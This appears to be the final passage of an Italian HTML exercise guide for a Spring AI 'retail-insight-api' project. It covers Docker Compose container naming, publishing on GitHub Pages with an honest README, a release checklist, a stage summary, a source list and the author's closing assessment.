+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 26 · Il nome dei contenitori</p>
+<p><strong>A cosa serve.</strong> Rendere leggibile <code>docker ps</code>.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Nel <code>docker-compose.yml</code> fissa <code>name: retail-insight</code> e <code>container_name</code> per ogni servizio: <code>retail-insight-pgvector</code> e <code>retail-insight-api</code>. Pubblica la porta del database solo su <code>127.0.0.1</code>.</p>
+<p class="code-title">docker-compose.yml (estratto)</p>
+<div class="hl"><pre><span></span>name: retail-insight
+services:
+  db:
+    image: pgvector/pgvector:pg16
+    container_name: retail-insight-pgvector
+    ports: ["127.0.0.1:5432:5432"]
+    volumes: [retail-insight-pgdata:/var/lib/postgresql/data]
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p><code>docker ps</code> mostra due nomi comprensibili.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Una porta pubblicata su <code>0.0.0.0</code> espone il database a tutta la rete locale.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Il file va verificato sul tuo computer: nel luogo dove è stato preparato non c'era Docker, quindi <code>docker compose up</code> non è mai stato eseguito.</p></details>
+</div>
+<div class="ex" id="es27">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 27 · GitHub Pages e README onesti</p>
+<p><strong>A cosa serve.</strong> Pubblicare una presentazione che dice la verità.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Crea <code>docs/</code> con una pagina statica (immagini, funzioni, diagrammi Mermaid) e un <code>.nojekyll</code>; attiva Pages dalla cartella <code>/docs</code>. Nel README inserisci gli screenshot e una nota: come sono stati fatti (modello simulato o reale).</p>
+<p><strong>Output atteso.</strong></p>
+<p>Dopo il push e l'attivazione (Impostazioni → Pages → ramo <code>main</code>, cartella <code>/docs</code>) la pagina compare in uno o due minuti.</p><details class="sol"><summary>Soluzione e commento</summary>
+<p>Un'immagine che mostra una chat «funzionante» ottenuta con un simulatore, presentata senza dirlo, è una scorrettezza in un portfolio: rifai gli screenshot della chat con la tua chiave.</p></details>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G9 · rilascio</p>
+<ol><li>Scrivi <code>Dockerfile</code> (3 fasi, utente non root), <code>docker-compose.yml</code>, <code>.dockerignore</code>, <code>ci.yml</code> (PostgreSQL pgvector, <code>mvn -B verify</code>).</li><li>Prepara <code>README.md</code> (In breve, Screenshot, 21 funzioni, Architettura Mermaid, Avvio rapido, Sicurezza, Test, Limiti noti, About, Licenza) e <code>documentazione/</code>.</li><li>Crea <code>docs/</code> per GitHub Pages.</li><li>Esegui i controlli dei segreti, poi <code>git tag v1.0.0</code>.</li><li>Dopo la tua verifica: <code>git remote add origin ...</code> e <code>git push -u origin main --tags</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li><code>mvn verify</code> verde in locale e nell'azione GitHub</li><li>nessun segreto tracciato (3 controlli dell'esercizio 25)</li><li>Pages risponde all'indirizzo <code>https://&lt;utente&gt;.github.io/retail-insight-api/</code></li><li>README: screenshot visibili, avviso sul simulatore se li hai fatti così</li></ul>
+</div>
+</div>
+<h2 id="riepilogo">Riepilogo</h2>
+<div class="tbl"><table><thead><tr><th>Tappa</th><th>Prova che hai finito</th></tr></thead><tbody><tr><td>G1</td><td>5 endpoint, errori leggibili, nessun segreto tracciato</td></tr><tr><td>G2</td><td><code>ModelGateway</code> unico; 503 senza chiave</td></tr><tr><td>G3</td><td>strumenti validati; <code>ReadOnlyDbIT</code> verde</td></tr><tr><td>G4</td><td>conversazioni con proprietario; memoria cancellabile</td></tr><tr><td>G5</td><td>indicizzazione idempotente; soglia motivata</td></tr><tr><td>G6</td><td>quota atomica; numeri verificati; Markdown ripulito</td></tr><tr><td>G7</td><td>login generico, CSRF, ruoli sul metodo, intestazioni</td></tr><tr><td>G8</td><td>21 voci, chat con Markdown e voce provata in un browser</td></tr><tr><td>G9</td><td>CI verde, Pages online, README onesto</td></tr></tbody></table></div>
+<h2 id="fonti">Fonti</h2>
+<ul><li><a href="https://docs.spring.io/spring-ai/reference/">Spring AI, documentazione di riferimento</a></li><li><a href="https://docs.spring.io/spring-boot/">Spring Boot, documentazione di riferimento</a></li><li><a href="https://docs.spring.io/spring-security/reference/">Spring Security, documentazione di riferimento</a></li><li><a href="https://www.rfc-editor.org/rfc/rfc9457">RFC 9457 · Problem Details for HTTP APIs</a></li><li><a href="https://genai.owasp.org/llm-top-10/">OWASP Top 10 for LLM Applications</a></li><li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html">OWASP Cheat Sheet · Cross-Site Request Forgery Prevention</a></li><li><a href="https://github.com/pgvector/pgvector">pgvector</a></li><li><a href="https://documentation.red-gate.com/flyway">Flyway, documentazione</a></li><li><a href="https://platform.openai.com/docs">OpenAI, documentazione API e prezzi</a></li><li><a href="https://developer.mozilla.org/docs/Web/API/Web_Speech_API">MDN · Web Speech API</a></li><li><a href="https://developer.mozilla.org/docs/Web/HTTP/Guides/CSP">MDN · Content-Security-Policy</a></li><li><a href="https://tabler.io/">Tabler</a></li><li><a href="https://mermaid.js.org/">Mermaid</a></li><li><a href="https://docs.github.com/pages">GitHub Pages, documentazione</a></li></ul>
+<h2 id="parere">Parere finale</h2>
+<div class="parere"><p><strong>Questo percorso funziona se lo fai in ordine e provi ogni tappa con il suo comando</strong>: la parte più istruttiva non è il chatbot, ma le prove che i confini reggono (database di sola lettura, quota atomica, CSRF, Markdown). Sono quelle che puoi raccontare in un colloquio con un output in mano.</p>
+<p>Due avvertenze oneste. Gli esercizi 4, 15, 24 e 27 dipendono da cose che qui non ho potuto provare (OpenAI reale, embedding reali, microfono, GitHub Pages): non fidarti dei valori d'esempio, misurali. E 9 tappe in 9 sessioni sono realistiche solo con una base Java già solida: se arrivi da pochi mesi di corso, mettine in conto 12–14.</p>
+</div>
+<footer>Guida G · Esercizi · progetto retail-insight-api · 12 dicembre 2026</footer>
+</div>
+<script type="module">
+import mermaid from 'https://cdn.jsdelivr.net/npm/mermaid@11.4.1/dist/mermaid.esm.min.mjs';
+mermaid.initialize({startOnLoad:true, theme:'base', themeVariables:{primaryColor:'#fffdf0',primaryBorderColor:'#e6a817',lineColor:'#8a6100',edgeLabelBackground:'#ffffff',tertiaryColor:'#ffffff',fontFamily:'IBM Plex Sans'}});
+</script>
+
+
+<script>window.addEventListener('beforeprint',()=>document.querySelectorAll('details').forEach(d=>{d.dataset.was=d.open;d.open=true}));window.addEventListener('afterprint',()=>document.querySelectorAll('details').forEach(d=>{d.open=d.dataset.was==='true'}));</script>
+</body>
+</html>
